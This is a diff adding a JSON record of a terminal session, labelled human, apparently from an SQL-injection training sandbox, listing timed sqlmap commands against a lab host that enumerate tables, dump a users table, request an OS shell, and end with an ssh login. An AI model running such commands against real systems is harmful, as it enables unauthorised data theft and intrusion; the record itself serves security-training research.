@@ -1,0 +1,200 @@
+{
+ "session_id": "svabensky-SQL_injection_sandbox-134-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1610615555.806,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "sqlmap",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "sqlmap -h",
+   "t_start": 16.128999948501587,
+   "t_enter": 16.128999948501587,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "python2 sqlmap -u http://server/ --id=1",
+   "t_start": 246.87599992752075,
+   "t_enter": 246.87599992752075,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "python2 sqlmap -u http://server/ --id=1",
+   "t_start": 269.4979999065399,
+   "t_enter": 269.4979999065399,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "python2 sqlmap -u http://server/ --data=\"id=1\"",
+   "t_start": 321.489000082016,
+   "t_enter": 321.489000082016,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "sqlmap -u http://server/ --data=\"id=1\"",
+   "t_start": 334.8829998970032,
+   "t_enter": 334.8829998970032,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "sqlmap -u http://server/ --random-agent",
+   "t_start": 444.5460000038147,
+   "t_enter": 444.5460000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "sqlmap -u http://server/ --random-agent --forms --crawl=2",
+   "t_start": 485.3619999885559,
+   "t_enter": 485.3619999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "sqlmap -u http://server/ --forms --crawl=2",
+   "t_start": 539.7439999580383,
+   "t_enter": 539.7439999580383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "sqlmap -u http://server/ --tables  --forms",
+   "t_start": 622.0610001087189,
+   "t_enter": 622.0610001087189,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "sqlmap -u http://server/ --tables  --forms",
+   "t_start": 852.0069999694824,
+   "t_enter": 852.0069999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "sqlmap -u http://server/ --tables  --forms",
+   "t_start": 880.9119999408722,
+   "t_enter": 880.9119999408722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "sqlmap -u http://server/ --tables \"users\"",
+   "t_start": 1036.2820000648499,
+   "t_enter": 1036.2820000648499,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "sqlmap -u http://server/ --help",
+   "t_start": 1154.4830000400543,
+   "t_enter": 1154.4830000400543,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "sqlmap -u http://server/ -D APP",
+   "t_start": 1286.7409999370575,
+   "t_enter": 1286.7409999370575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "sqlmap -u http://server/ -D APP -T users --dump",
+   "t_start": 1427.6619999408722,
+   "t_enter": 1427.6619999408722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "sqlmap -u http://server/ --forms -D app -T users --dump",
+   "t_start": 1490.2880001068115,
+   "t_enter": 1490.2880001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "sqlmap -u http://server/ --help",
+   "t_start": 1797.4500000476837,
+   "t_enter": 1797.4500000476837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "sqlmap -u http://server/ --os-shell",
+   "t_start": 1892.4159998893738,
+   "t_enter": 1892.4159998893738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "sqlmap -u http://server/user.php?user=admin --os-shell",
+   "t_start": 2051.7850000858307,
+   "t_enter": 2051.7850000858307,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "ssh bob@server",
+   "t_start": 2831.121999979019,
+   "t_enter": 2831.121999979019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
